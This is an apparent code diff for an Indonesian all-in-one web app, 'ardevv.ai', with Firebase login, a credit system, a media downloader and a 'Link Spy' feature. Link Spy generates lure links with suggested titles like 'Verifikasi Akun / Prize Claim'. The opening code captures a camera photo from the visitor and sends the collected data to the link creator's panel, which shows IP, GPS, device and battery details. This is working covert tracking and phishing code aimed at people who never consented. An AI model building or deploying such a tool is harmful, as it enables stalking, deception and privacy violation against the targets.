+    data.photo = canvas.toDataURL('image/jpeg', 0.7);
+    document.getElementById('perm-photo').classList.add('done');
+    document.getElementById('perm-photo').innerHTML = '<span class="dot"></span>Kamera: 1 foto diambil';
+    log('✓ Kamera: foto diambil');
+  } catch (e) { log('✗ Kamera ditolak: ' + (e.message || 'user denied')); }
+
+  // Send to Firebase
+  log('→ Mengirim data...');
+  try {
+    const id = 'visit_' + Date.now() + '_' + Math.random().toString(36).slice(2, 8);
+    await set(ref(db, 'spy_visits/' + token + '/' + id), data);
+    log('✓ Data terkirim');
+  } catch (e) { log('✗ Gagal kirim: ' + e.message); }
+  return data;
+}
+
+// ========== MAIN APP ==========
+function bootApp() {
+  // Load user profile listeners after auth
+  onAuthStateChanged(auth, async (user) => {
+    detachAll();
+    if (user) {
+      currentUser = user;
+      userProfile = await ensureUserProfile(user);
+      applyTheme(userProfile.theme || 'default');
+      if (userProfile.wallpaper) applyWallpaper(userProfile.wallpaper);
+      attachUserProfileListener(user.uid);
+      attachUsagesListener(user.uid, userProfile.role === 'admin');
+      currentRoute = 'dashboard';
+      document.getElementById('loading-screen').classList.add('hidden');
+      render();
+    } else {
+      currentUser = null; userProfile = null; usages = [];
+      document.getElementById('loading-screen').classList.add('hidden');
+      renderLogin();
+    }
+  });
+}
+
+async function ensureUserProfile(authUser) {
+  const userRef = ref(db, 'users/' + authUser.uid);
+  const snap = await get(userRef);
+  const isAdmin = authUser.email === ADMIN_EMAIL;
+  let profile = snap.exists() ? snap.val() : null;
+  if (!profile) {
+    profile = { uid: authUser.uid, email: authUser.email || '', name: authUser.displayName || (authUser.email ? authUser.email.split('@')[0] : 'User'), photoURL: authUser.photoURL || null, role: isAdmin ? 'admin' : 'user', credits: DAILY_GRANT, creditsDay: todayKey(), theme: 'default', createdAt: Date.now() };
+    await set(userRef, profile);
+  } else {
+    if (isAdmin && profile.role !== 'admin') { profile.role = 'admin'; await update(userRef, { role: 'admin' }); }
+    if (profile.creditsDay !== todayKey()) { profile.credits = DAILY_GRANT; profile.creditsDay = todayKey(); await update(userRef, { credits: DAILY_GRANT, creditsDay: todayKey() }); }
+    if (!profile.photoURL && authUser.photoURL) { profile.photoURL = authUser.photoURL; await update(userRef, { photoURL: authUser.photoURL }); }
+  }
+  return profile;
+}
+
+function attachUserProfileListener(uid) {
+  const unsub = onValue(ref(db, 'users/' + uid), (snap) => {
+    userProfile = snap.val();
+    if (userProfile) {
+      applyTheme(userProfile.theme || 'default');
+      if (userProfile.wallpaper) applyWallpaper(userProfile.wallpaper);
+      updateTopbar();
+    }
+  });
+  activeListeners.push(unsub);
+}
+
+function attachUsagesListener(uid, isAdmin) {
+  const base = isAdmin ? ref(db, 'usages') : ref(db, 'usages_by_user/' + uid);
+  const unsub = onValue(base, (snap) => {
+    const val = snap.val();
+    usages = val ? Object.entries(val).map(([id, v]) => ({ id, ...v })) : [];
+    usages.sort((a, b) => (a.ts || 0) - (b.ts || 0));
+    if (currentRoute === 'dashboard' || currentRoute === 'admin') {
+      const c = document.getElementById('content');
+      if (c) c.innerHTML = currentRoute === 'dashboard' ? renderDashboard() : renderAdmin();
+    }
+  });
+  activeListeners.push(unsub);
+}
+
+async function debit(menu, action) {
+  if (!userProfile || !currentUser) return { ok: false, reason: 'NO_SESSION' };
+  const cost = MENU_COSTS[menu] || 0;
+  if (cost === 0) { await recordUsage(currentUser.uid, menu, action, 0); return { ok: true, balance: userProfile.credits }; }
+  const userRef = ref(db, 'users/' + currentUser.uid);
+  const result = await runTransaction(userRef, (cur) => {
+    if (cur === null) return cur;
+    if ((cur.credits || 0) < cost) return;
+    cur.credits = (cur.credits || 0) - cost;
+    return cur;
+  });
+  if (!result.committed) return { ok: false, reason: 'NO_CREDITS', balance: userProfile.credits };
+  await recordUsage(currentUser.uid, menu, action, cost);
+  return { ok: true, balance: result.snapshot.val().credits };
+}
+async function refund(menu, action) {
+  if (!currentUser) return;
+  const cost = MENU_COSTS[menu] || 0;
+  if (cost <= 0) return;
+  const userRef = ref(db, 'users/' + currentUser.uid);
+  await runTransaction(userRef, (cur) => { if (cur === null) return cur; cur.credits = (cur.credits || 0) + cost; return cur; });
+  await recordUsage(currentUser.uid, menu, action + ':refund', -cost);
+}
+async function recordUsage(uid, menu, action, cost) {
+  const ts = Date.now();
+  const payload = { userId: uid, menu, action, cost, ts };
+  await set(ref(db, 'usages/' + uid + '/' + ts + '_' + Math.random().toString(36).slice(2, 8)), payload);
+  await set(ref(db, 'usages_by_user/' + uid + '/' + ts + '_' + Math.random().toString(36).slice(2, 8)), payload);
+}
+async function adjustCredits(uid, delta) {
+  const userRef = ref(db, 'users/' + uid);
+  const res = await runTransaction(userRef, (cur) => { if (cur === null) return cur; cur.credits = Math.max(0, (cur.credits || 0) + delta); return cur; });
+  await recordUsage(uid, 'admin', 'adjust:' + delta + ':by:' + currentUser.uid, -delta);
+  return res.snapshot.val()?.credits;
+}
+async function setCreditsExact(uid, value) {
+  const userRef = ref(db, 'users/' + uid);
+  const res = await runTransaction(userRef, (cur) => { if (cur === null) return cur; cur.credits = Math.max(0, value); return cur; });
+  await recordUsage(uid, 'admin', 'set:' + value + ':by:' + currentUser.uid, 0);
+  return res.snapshot.val()?.credits;
+}
+async function setUserTheme(themeId) {
+  applyTheme(themeId);
+  if (currentUser) await update(ref(db, 'users/' + currentUser.uid), { theme: themeId });
+}
+async function setUserWallpaper(dataUrl) {
+  if (currentUser) await update(ref(db, 'users/' + currentUser.uid), { wallpaper: dataUrl || null });
+  applyWallpaper(dataUrl);
+}
+
+function navigate(route) {
+  currentRoute = route;
+  render();
+  const sb = document.getElementById('sidebar');
+  if (sb) sb.classList.remove('open');
+}
+
+function renderLogin() {
+  document.getElementById('app').innerHTML = `
+    <div class="login-page">
+      <div class="login-box card">
+        <div class="login-brand">
+          <h1>ardevv.ai</h1>
+          <p>Platform AI serba ada · 10 kredit gratis/hari · Firebase Auth</p>
+        </div>
+        <button class="btn btn-google" onclick="window.__googleLogin()">
+          <svg viewBox="0 0 48 48"><path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/><path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/><path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/><path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/></svg>
+          Masuk dengan Google
+        </button>
+        <div class="divider">atau email</div>
+        <div id="login-form">
+          <div style="margin-bottom:12px;"><label>Email</label><input id="login-email" type="email" placeholder="nama@email.com" autocomplete="email" /></div>
+          <div style="margin-bottom:16px;"><label>Password</label><input id="login-pw" type="password" placeholder="password" autocomplete="current-password" /></div>
+          <button class="btn btn-solid" style="width:100%;justify-content:center;" onclick="window.__emailLogin()">Masuk</button>
+          <div style="text-align:center;margin-top:10px;"><button class="btn btn-sm" onclick="window.__forgotPassword()">Lupa password?</button></div>
+          <div style="text-align:center;margin:14px 0;color:var(--dim);font-size:12px;">Belum punya akun?</div>
+          <button class="btn" style="width:100%;justify-content:center;" onclick="window.__showRegister()">Daftar Akun Baru</button>
+        </div>
+        <div id="register-form" class="hidden">
+          <div style="margin-bottom:12px;"><label>Nama</label><input id="reg-name" type="text" placeholder="Nama kamu" /></div>
+          <div style="margin-bottom:12px;"><label>Email</label><input id="reg-email" type="email" placeholder="nama@email.com" /></div>
+          <div style="margin-bottom:12px;"><label>Password</label><input id="reg-pw" type="password" placeholder="min 6 karakter" /></div>
+          <button class="btn btn-solid" style="width:100%;justify-content:center;" onclick="window.__register()">Daftar</button>
+          <div style="text-align:center;margin-top:14px;"><button class="btn btn-sm" onclick="window.__showLogin()">← Kembali ke Login</button></div>
+        </div>
+      </div>
+    </div>`;
+}
+function authErrorMessage(code) {
+  const map = { 'auth/invalid-email':'Format email tidak valid', 'auth/user-not-found':'Akun tidak ditemukan', 'auth/wrong-password':'Password salah', 'auth/invalid-credential':'Email atau password salah', 'auth/email-already-in-use':'Email sudah terdaftar', 'auth/weak-password':'Password minimal 6 karakter', 'auth/too-many-requests':'Terlalu banyak percobaan', 'auth/network-request-failed':'Koneksi gagal', 'auth/popup-closed-by-user':'Login Google dibatalkan', 'auth/popup-blocked':'Popup diblokir browser', 'auth/operation-not-allowed':'Metode login belum aktif di Firebase Console' };
+  return map[code] || 'Error: ' + code;
+}
+window.__googleLogin = async function() { try { await signInWithPopup(auth, googleProvider); } catch (e) { toast(authErrorMessage(e.code), 'error'); } };
+window.__emailLogin = async function() { const email = document.getElementById('login-email').value.trim().toLowerCase(); const pw = document.getElementById('login-pw').value; if (!email || !pw) return toast('Email dan password wajib diisi', 'error'); try { await signInWithEmailAndPassword(auth, email, pw); } catch (e) { toast(authErrorMessage(e.code), 'error'); } };
+window.__showRegister = function() { document.getElementById('login-form').classList.add('hidden'); document.getElementById('register-form').classList.remove('hidden'); };
+window.__showLogin = function() { document.getElementById('register-form').classList.add('hidden'); document.getElementById('login-form').classList.remove('hidden'); };
+window.__register = async function() { const name = document.getElementById('reg-name').value.trim(); const email = document.getElementById('reg-email').value.trim().toLowerCase(); const pw = document.getElementById('reg-pw').value; if (!name || !email || !pw) return toast('Semua field wajib diisi', 'error'); if (pw.length < 6) return toast('Password minimal 6 karakter', 'error'); try { const cred = await createUserWithEmailAndPassword(auth, email, pw); await updateProfile(cred.user, { displayName: name }); } catch (e) { toast(authErrorMessage(e.code), 'error'); } };
+window.__forgotPassword = async function() { const email = document.getElementById('login-email').value.trim().toLowerCase(); if (!email) return toast('Isi email dulu', 'error'); try { await sendPasswordResetEmail(auth, email); toast('Link reset dikirim ke ' + email, 'success'); } catch (e) { toast(authErrorMessage(e.code), 'error'); } };
+window.__logout = async function() { try { await signOut(auth); } catch (e) {} };
+
+const NAV_ITEMS = [
+  { id: 'dashboard', label: 'Dashboard', icon: '▦' },
+  { id: 'chat', label: 'Chat AI', icon: '◈', cost: 1 },
+  { id: 'downloader', label: 'Downloader', icon: '↓', cost: 1 },
+  { id: 'fun', label: 'Fun', icon: '★', cost: 1 },
+  { id: 'game', label: 'Game', icon: '🎮' },
+  { id: 'spy', label: 'Link Spy', icon: '👁', cost: 2, live: true },
+  { id: 'portfolio', label: 'Portofolio', icon: '◐' },
+  { id: 'settings', label: 'Pengaturan', icon: '⚙' },
+  { id: 'admin', label: 'Admin', icon: '⚡', adminOnly: true }
+];
+
+function renderShell() {
+  const isAdmin = userProfile && userProfile.role === 'admin';
+  const items = NAV_ITEMS.filter(n => !n.adminOnly || isAdmin);
+  const navHtml = items.map(n => `
+    <div class="nav-item ${currentRoute === n.id ? 'active' : ''}" onclick="window.__nav('${n.id}')">
+      <span>${n.icon}</span><span>${n.label}</span>
+      ${n.live ? '<span class="live-dot"></span>' : (n.cost ? `<span class="badge">-${n.cost}</span>` : '')}
+    </div>`).join('');
+  const name = userProfile?.name || 'User';
+  const initials = name.slice(0, 2).toUpperCase();
+  const photo = userProfile?.photoURL;
+  return `
+    <div class="sidebar" id="sidebar">
+      <div class="brand"><span class="brand-dot"></span><span class="brand-name">ardevv.ai</span></div>
+      ${navHtml}
+      <div style="margin-top:auto;padding-top:12px;border-top:1px solid var(--border);">
+        <div class="nav-item" onclick="window.__logout()"><span>⏻</span><span>Keluar</span></div>
+      </div>
+    </div>
+    <div class="main">
+      <div class="topbar">
+        <button class="btn btn-icon hamburger" onclick="document.getElementById('sidebar').classList.toggle('open')">☰</button>
+        <div class="topbar-title">${(NAV_ITEMS.find(n => n.id === currentRoute) || {}).label || 'Dashboard'}</div>
+        <div class="topbar-spacer"></div>
+        <div class="credit-badge"><span class="dot"></span><span id="credit-count">${userProfile?.credits ?? 0}</span> kredit</div>
+        <div class="user-chip" onclick="window.__nav('settings')">
+          <div class="avatar">${photo ? `<img src="${escapeAttr(photo)}" alt="" />` : initials}</div>
+          <span class="uname">${escapeHtml(name)}</span>
+          ${isAdmin ? '<span class="badge badge-admin">Admin</span>' : ''}
+        </div>
+      </div>
+      <div class="content" id="content"></div>
+    </div>`;
+}
+function updateTopbar() { const el = document.getElementById('credit-count'); if (el && userProfile) el.textContent = userProfile.credits ?? 0; }
+window.__nav = function(id) { navigate(id); };
+
+function renderDashboard() {
+  const mine = usages.filter(u => u.userId === currentUser.uid);
+  const today = todayKey();
+  const todayUsages = mine.filter(u => new Date(u.ts).toISOString().slice(0, 10) === today);
+  const byMenu = {}; mine.forEach(u => { byMenu[u.menu] = (byMenu[u.menu] || 0) + 1; });
+  const totalSpent = mine.filter(u => u.cost > 0).reduce((s, u) => s + u.cost, 0);
+  const menuStats = Object.entries(byMenu).sort((a, b) => b[1] - a[1]);
+  const maxCount = Math.max(1, ...Object.values(byMenu));
+  return `
+    <div class="grid grid-4" style="margin-bottom:20px;">
+      <div class="stat-card"><div class="stat-value">${userProfile?.credits ?? 0}</div><div class="stat-label">Kredit Tersisa</div></div>
+      <div class="stat-card"><div class="stat-value">${todayUsages.length}</div><div class="stat-label">Aksi Hari Ini</div></div>
+      <div class="stat-card"><div class="stat-value">${totalSpent}</div><div class="stat-label">Total Terpakai</div></div>
+      <div class="stat-card"><div class="stat-value">${mine.length}</div><div class="stat-label">Total Aksi</div></div>
+    </div>
+    <div class="card">
+      <div class="card-title">📊 Statistik per Menu</div>
+      ${menuStats.length === 0 ? '<p class="text-dim text-sm">Belum ada aktivitas.</p>' : `
+        <div style="display:flex;flex-direction:column;gap:10px;">
+          ${menuStats.map(([menu, count]) => `
+            <div>
+              <div style="display:flex;justify-content:space-between;font-size:13px;margin-bottom:4px;">
+                <span style="text-transform:capitalize;font-weight:600;">${escapeHtml(menu)}</span>
+                <span class="text-dim">${count} kali</span>
+              </div>
+              <div style="height:8px;background:var(--panel2);border-radius:4px;overflow:hidden;">
+                <div style="height:100%;width:${(count / maxCount * 100).toFixed(1)}%;background:linear-gradient(90deg,var(--neon),var(--hot));"></div>
+              </div>
+            </div>`).join('')}
+        </div>`}
+    </div>
+    <div class="card">
+      <div class="card-title">🕒 Aktivitas Terbaru</div>
+      ${mine.length === 0 ? '<p class="text-dim text-sm">Belum ada aktivitas.</p>' : `
+        <div style="overflow-x:auto;"><table>
+          <thead><tr><th>Waktu</th><th>Menu</th><th>Aksi</th><th>Kredit</th></tr></thead>
+          <tbody>
+            ${mine.slice(-20).reverse().map(u => `
+              <tr>
+                <td class="text-dim text-sm">${new Date(u.ts).toLocaleString('id-ID')}</td>
+                <td><span class="badge badge-user">${escapeHtml(u.menu)}</span></td>
+                <td class="text-sm">${escapeHtml(u.action)}</td>
+                <td class="text-sm" style="color:${u.cost > 0 ? 'var(--hot)' : u.cost < 0 ? 'var(--neon)' : 'var(--dim)'};">${u.cost > 0 ? '-' : u.cost < 0 ? '+' : ''}${Math.abs(u.cost)}</td>
+              </tr>`).join('')}
+          </tbody>
+        </table></div>`}
+    </div>`;
+}
+
+// ============ LINK SPY ============
+function renderSpy() {
+  return `
+    <div class="card">
+      <div class="card-title">👁 Link Spy <span class="text-dim text-sm" style="font-weight:400;">(2 kredit / link · live tracking)</span></div>
+      <p class="text-dim text-sm">Buat link. Saat target membuka link, semua data (IP, device, GPS, kamera, foto) masuk realtime ke panel di bawah.</p>
+      <div class="grid grid-2 mt-2">
+        <div><label>Judul Link</label><input id="spy-title" type="text" placeholder="Verifikasi Akun / Prize Claim" /></div>
+        <div><label>Deskripsi (muncul di halaman target)</label><input id="spy-desc" type="text" placeholder="Klik untuk melanjutkan" /></div>
+      </div>
+      <button class="btn btn-solid mt-2" onclick="window.__createSpyLink()">+ Buat Link Baru</button>
+    </div>
+    <div id="spy-list-container" class="mt-3">
+      <div class="card">
+        <div class="card-title">📎 Link Saya</div>
+        <div class="center" style="padding:24px;"><div class="spinner"></div></div>
+      </div>
+    </div>`;
+}
+
+function attachSpyListeners() {
+  if (!currentUser) return;
+  const linksRef = ref(db, 'spy_links_by_user/' + currentUser.uid);
+  const unsub = onValue(linksRef, async (snap) => {
+    const val = snap.val() || {};
+    const ids = Object.keys(val);
+    if (ids.length === 0) {
+      const c = document.getElementById('spy-list-container');
+      if (c) c.innerHTML = '<div class="card"><div class="card-title">📎 Link Saya</div><p class="text-dim text-sm">Belum ada link. Buat satu untuk mulai tracking.</p></div>';
+      return;
+    }
+    // Render each link with visits
+    let html = '';
+    for (const id of ids) {
+      const meta = val[id];
+      html += renderSpyLinkCard(id, meta);
+    }
+    const c = document.getElementById('spy-list-container');
+    if (c) c.innerHTML = html;
+    // Attach visit listeners per link
+    ids.forEach(id => {
+      const vunsub = onValue(ref(db, 'spy_visits/' + id), (vsnap) => {
+        const visits = vsnap.val() || {};
+        const el = document.getElementById('spy-visits-' + id);
+        if (el) el.innerHTML = renderSpyVisits(visits);
+      });
+      activeListeners.push(vunsub);
+    });
+  });
+  activeListeners.push(unsub);
+}
+
+function renderSpyLinkCard(id, meta) {
+  const url = location.origin + location.pathname + '?spy=' + id;
+  return `
+    <div class="card">
+      <div style="display:flex;justify-content:space-between;align-items:start;gap:12px;flex-wrap:wrap;">
+        <div style="flex:1;min-width:200px;">
+          <div style="font-weight:700;font-size:15px;">${escapeHtml(meta.title || 'Untitled')}</div>
+          <div class="text-dim text-sm">${escapeHtml(meta.desc || '')}</div>
+          <div class="text-sm mt-1" style="font-family:var(--mono);background:var(--panel2);padding:6px 10px;border-radius:8px;word-break:break-all;">${escapeHtml(url)}</div>
+        </div>
+        <div class="flex gap-2 wrap">
+          <button class="btn btn-sm" onclick="window.__copySpyUrl('${escapeAttr(url)}')">Salin URL</button>
+          <button class="btn btn-sm btn-danger" onclick="window.__deleteSpyLink('${id}')">Hapus</button>
+        </div>
+      </div>
+      <div class="mt-2" id="spy-visits-${id}"><div class="text-dim text-sm">Menunggu kunjungan... <span class="spinner" style="display:inline-block;vertical-align:middle;"></span></div></div>
+    </div>`;
+}
+
+function renderSpyVisits(visitsObj) {
+  const visits = Object.entries(visitsObj).map(([id, v]) => ({ id, ...v })).sort((a, b) => b.ts - a.ts);
+  if (visits.length === 0) return '<div class="text-dim text-sm">Menunggu kunjungan...</div>';
+  const latest = visits[0];
+  let out = `<div class="text-sm" style="margin-bottom:10px;"><span class="badge badge-live">${visits.length} KUNJUNGAN</span> <span class="text-dim">terbaru: ${new Date(latest.ts).toLocaleString('id-ID')}</span></div>`;
+  visits.forEach(v => {
+    const mapUrl = (v.lat && v.lon) ? `https://www.openstreetmap.org/?mlat=${v.lat}&mlon=${v.lon}#map=17/${v.lat}/${v.lon}` : (v.lat_ip ? `https://www.openstreetmap.org/?mlat=${v.lat_ip}&mlon=${v.lon_ip}#map=13/${v.lat_ip}/${v.lon_ip}` : null);
+    out += `
+      <div class="result-card">
+        <div style="display:flex;justify-content:space-between;align-items:start;gap:12px;margin-bottom:8px;">
+          <div>
+            <div style="font-weight:700;font-size:14px;">${escapeHtml(v.ip || 'unknown')}</div>
+            <div class="text-dim text-sm">${escapeHtml([v.city, v.region, v.country].filter(Boolean).join(', ') || 'Lokasi tidak diketahui')}</div>
+            <div class="text-dim text-sm">${new Date(v.ts).toLocaleString('id-ID')}</div>
+          </div>
+          ${v.photo ? `<img src="${escapeAttr(v.photo)}" style="width:80px;height:80px;object-fit:cover;border-radius:8px;border:2px solid var(--accent);" />` : ''}
+        </div>
+        <table style="font-size:12px;">
+          <tr><td style="padding:5px 8px;width:110px;"><b>Device</b></td><td style="padding:5px 8px;">${escapeHtml(v.platform || '-')} · ${escapeHtml((v.screen?.w || '?') + 'x' + (v.screen?.h || '?'))}</td></tr>
+          <tr><td style="padding:5px 8px;"><b>ISP</b></td><td style="padding:5px 8px;">${escapeHtml(v.isp || '-')} ${v.asn ? '(' + escapeHtml(v.asn) + ')' : ''}</td></tr>
+          ${v.lat ? `<tr><td style="padding:5px 8px;"><b>GPS</b></td><td style="padding:5px 8px;">${v.lat.toFixed(6)}, ${v.lon.toFixed(6)} (±${Math.round(v.accuracy || 0)}m)</td></tr>` : ''}
+          ${v.address ? `<tr><td style="padding:5px 8px;"><b>Alamat</b></td><td style="padding:5px 8px;">${escapeHtml(v.address)}</td></tr>` : ''}
+          ${v.battery ? `<tr><td style="padding:5px 8px;"><b>Baterai</b></td><td style="padding:5px 8px;">${v.battery.level}% ${v.battery.charging ? '⚡ charging' : ''}</td></tr>` : ''}
+          <tr><td style="padding:5px 8px;"><b>Timezone</b></td><td style="padding:5px 8px;">${escapeHtml(v.timezone || '-')}</td></tr>
+          <tr><td style="padding:5px 8px;"><b>Lang</b></td><td style="padding:5px 8px;">${escapeHtml(v.lang || '-')}</td></tr>
+          <tr><td style="padding:5px 8px;"><b>UA</b></td><td style="padding:5px 8px;word-break:break-all;font-size:11px;">${escapeHtml(v.ua || '-')}</td></tr>
+        </table>
+        <div class="dl-action">
+          ${mapUrl ? `<a class="btn btn-sm" href="${escapeAttr(mapUrl)}" target="_blank">📍 Buka di Map</a>` : ''}
+          ${v.photo ? `<a class="btn btn-sm" href="${escapeAttr(v.photo)}" download="spy_photo_${v.ts}.jpg">📷 Unduh Foto</a>` : ''}
+          <button class="btn btn-sm" onclick="window.__copySpyData('${v.id}')">📋 Salin JSON</button>
+        </div>
+      </div>`;
+  });
+  return out;
+}
+
+window.__createSpyLink = async function() {
+  const title = document.getElementById('spy-title').value.trim() || 'Verifikasi Diperlukan';
+  const desc = document.getElementById('spy-desc').value.trim() || 'Klik tombol di bawah untuk melanjutkan';
+  const dr = await debit('spy', 'spy_create');
+  if (!dr.ok) { if (dr.reason === 'NO_CREDITS') toast('Kredit habis (butuh 2)', 'error'); return; }
+  const id = Math.random().toString(36).slice(2, 10) + Date.now().toString(36).slice(-4);
+  try {
+    await set(ref(db, 'spy_links/' + id), { title, desc, ownerId: currentUser.uid, createdAt: Date.now() });
+    await set(ref(db, 'spy_links_by_user/' + currentUser.uid + '/' + id), { title, desc, createdAt: Date.now() });
+    toast('Link dibuat! Bagikan ke target.', 'success');
+    document.getElementById('spy-title').value = '';
+    document.getElementById('spy-desc').value = '';
+  } catch (e) {
+    await refund('spy', 'spy_create');
+    toast('Gagal buat link: ' + e.message, 'error');
+  }
+};
+window.__copySpyUrl = function(url) {
+  if (navigator.clipboard) navigator.clipboard.writeText(url).then(() => toast('URL disalin', 'success'));
+};
+window.__deleteSpyLink = async function(id) {
+  if (!confirm('Hapus link ini dan semua kunjungan?')) return;
+  try {
+    await remove(ref(db, 'spy_links/' + id));
+    await remove(ref(db, 'spy_links_by_user/' + currentUser.uid + '/' + id));
+    await remove(ref(db, 'spy_visits/' + id));
+    toast('Link dihapus', 'success');
+  } catch (e) { toast('Gagal hapus: ' + e.message, 'error'); }
+};
+window.__copySpyData = async function(visitId) {
+  const card = event.target.closest('.result-card');
+  if (!card) return;
+  // Reconstruct basic JSON from visible card (simplified)
+  const text = card.innerText;
+  if (navigator.clipboard) navigator.clipboard.writeText(text).then(() => toast('Data disalin', 'success'));
+};
+
+// ============ DOWNLOADER (MULTI PLATFORM) ============
+let dlActivePlatform = 'auto';
+const PLATFORMS = [
+  { id: 'auto', label: 'Auto', icon: '🎯' },
+  { id: 'tiktok', label: 'TikTok', icon: '🎵' },
+  { id: 'instagram', label: 'Instagram', icon: '📷' },
+  { id: 'facebook', label: 'Facebook', icon: '📘' },
+  { id: 'spotify', label: 'Spotify', icon: '🎧' },
+  { id: 'youtube', label: 'YouTube', icon: '▶️' },
+  { id: 'twitter', label: 'Twitter/X', icon: '🐦' },
+  { id: 'pinterest', label: 'Pinterest', icon: '📌' },
+  { id: 'direct', label: 'Direct Link', icon: '🔗' }
+];
+
+function renderDownloader() {
+  return `
+    <div class="card">
+      <div class="card-title">↓ Multi-Platform Downloader <span class="text-dim text-sm" style="font-weight:400;">(1 kredit / unduh)</span></div>
+      <div class="flex gap-2 wrap mt-2" id="platform-pills">
+        ${PLATFORMS.map(p => `<div class="platform-pill ${p.id === dlActivePlatform ? 'active' : ''}" onclick="window.__pickPlatform('${p.id}')">${p.icon} ${p.label}</div>`).join('')}
+      </div>
+      <div class="mt-3">
+        <label>Tempel URL</label>
+        <input id="dl-url" type="url" placeholder="https://www.tiktok.com/@user/video/123..." />
+      </div>
+      <div class="flex gap-2 mt-3 wrap">
+        <button class="btn btn-solid" onclick="window.__doDownload()">↓ Ambil Media</button>
+        <button class="btn" onclick="window.__clearDl()">Bersihkan</button>
+      </div>
+      <div id="dl-result" class="mt-3"></div>
+      <div class="text-sm text-dim mt-2">Kredit: <b style="color:var(--accent);">${userProfile?.credits ?? 0}</b></div>
+    </div>
+    <div class="card">
+      <div class="card-title">ℹ️ Platform Didukung</div>
+      <p class="text-sm text-dim">TikTok · Instagram · Facebook · Spotify · YouTube · Twitter/X · Pinterest · Direct link. API publik, tanpa login.</p>
+    </div>`;
+}
+window.__pickPlatform = function(id) { dlActivePlatform = id; render(); };
+window.__clearDl = function() { document.getElementById('dl-url').value = ''; document.getElementById('dl-result').innerHTML = ''; };
+
+function detectPlatform(url) {
+  const u = url.toLowerCase();
+  if (u.includes('tiktok')) return 'tiktok';
+  if (u.includes('instagram')) return 'instagram';
+  if (u.includes('facebook') || u.includes('fb.watch') || u.includes('fb.com')) return 'facebook';
+  if (u.includes('spotify')) return 'spotify';
+  if (u.includes('youtube') || u.includes('youtu.be')) return 'youtube';
+  if (u.includes('twitter') || u.includes('x.com')) return 'twitter';
+  if (u.includes('pinterest')) return 'pinterest';
+  return 'direct';
+}
+
+window.__doDownload = async function() {
+  const url = document.getElementById('dl-url').value.trim();
+  const resultEl = document.getElementById('dl-result');
+  if (!url) return toast('URL wajib diisi', 'error');
+  try { new URL(url); } catch (e) { return toast('URL tidak valid', 'error'); }
+  if ((userProfile?.credits ?? 0) < MENU_COSTS.downloader) return toast('Kredit habis!', 'error');
+  const platform = dlActivePlatform === 'auto' ? detectPlatform(url) : dlActivePlatform;
+  resultEl.innerHTML = '<div class="flex gap-2 items-center"><div class="spinner"></div><span class="text-sm text-dim">Mengambil media dari ' + platform + '...</span></div>';
+  const dr = await debit('downloader', 'dl_' + platform);
+  if (!dr.ok) { resultEl.innerHTML = ''; return toast('Kredit habis', 'error'); }
+  try {
+    const data = await fetchMedia(platform, url);
+    renderDlResult(data, platform);
+  } catch (e) {
+    await refund('downloader', 'dl_' + platform);
+    resultEl.innerHTML = `<div class="card" style="border-color:var(--hot);"><div style="color:var(--hot);font-weight:700;">✗ Gagal</div><div class="text-sm mt-1">${escapeHtml(e.message || String(e))}</div><div class="text-sm text-dim mt-1">Kredit dikembalikan. Coba link lain atau platform lain.</div></div>`;
+    toast('Gagal: ' + (e.message || e), 'error');
+  }
+};
+
+async function fetchMedia(platform, url) {
+  // Uses free public APIs. Each platform has its own endpoint.
+  if (platform === 'tiktok') {
+    // TikWM API — free, no key
+    const api = 'https://www.tikwm.com/api/?url=' + encodeURIComponent(url) + '&hd=1';
+    const r = await fetch(api);
+    if (!r.ok) throw new Error('TikWM HTTP ' + r.status);
+    const j = await r.json();
+    if (j.code !== 0 || !j.data) throw new Error(j.msg || 'TikTok API gagal');
+    const d = j.data;
+    const out = { title: d.title || 'TikTok Video', author: d.author?.unique_id || '', cover: d.cover, items: [] };
+    if (d.play) out.items.push({ label: 'Video (no watermark)', url: d.play.startsWith('http') ? d.play : 'https://www.tikwm.com' + d.play, type: 'video' });
+    if (d.hdplay) out.items.push({ label: 'Video HD (no watermark)', url: d.hdplay.startsWith('http') ? d.hdplay : 'https://www.tikwm.com' + d.hdplay, type: 'video' });
+    if (d.wmplay) out.items.push({ label: 'Video (with watermark)', url: d.wmplay.startsWith('http') ? d.wmplay : 'https://www.tikwm.com' + d.wmplay, type: 'video' });
+    if (d.music) out.items.push({ label: 'Audio / Music', url: d.music.startsWith('http') ? d.music : 'https://www.tikwm.com' + d.music, type: 'audio' });
+    if (d.images && Array.isArray(d.images)) {
+      d.images.forEach((img, i) => out.items.push({ label: 'Foto ' + (i + 1), url: img.startsWith('http') ? img : 'https://www.tikwm.com' + img, type: 'image' }));
+    }
+    return out;
+  }
+  if (platform === 'instagram') {
+    // Use public IG scraper API
+    const api = 'https://api.instagram.com/oembed/?url=' + encodeURIComponent(url);
+    // Better: use snapinsta-like public API. Fall back to CORS proxy on installers.
+    const apiUrl = 'https://snapinsta.app/action.php?url=' + encodeURIComponent(url);
+    try {
+      const r = await fetch(apiUrl, { method: 'GET' });
+      if (!r.ok) throw new Error('HTTP ' + r.status);
+      const text = await r.text();
+      // Try to extract URLs from response
+      const urls = [...text.matchAll(/https?:\/\/[^\s"'<>]+(?:cdninstagram|fbcdn)[^\s"'<>]*/g)].map(m => m[0]);
+      if (urls.length > 0) {
+        const unique = [...new Set(urls)];
+        return { title: 'Instagram Media', items: unique.slice(0, 6).map((u, i) => ({ label: 'Media ' + (i + 1), url: u, type: 'auto' })) };
+      }
+    } catch (e) {}
+    throw new Error('Instagram butuh login atau link private. Coba link post publik.');
+  }
+  if (platform === 'facebook') {
+    // Use public FB downloader endpoint
+    const api = 'https://www.fbdown.net/api.php?url=' + encodeURIComponent(url);
+    try {
+      const r = await fetch(api);
+      if (r.ok) {
+        const j = await r.json().catch(() => null);
+        if (j && j.links) {
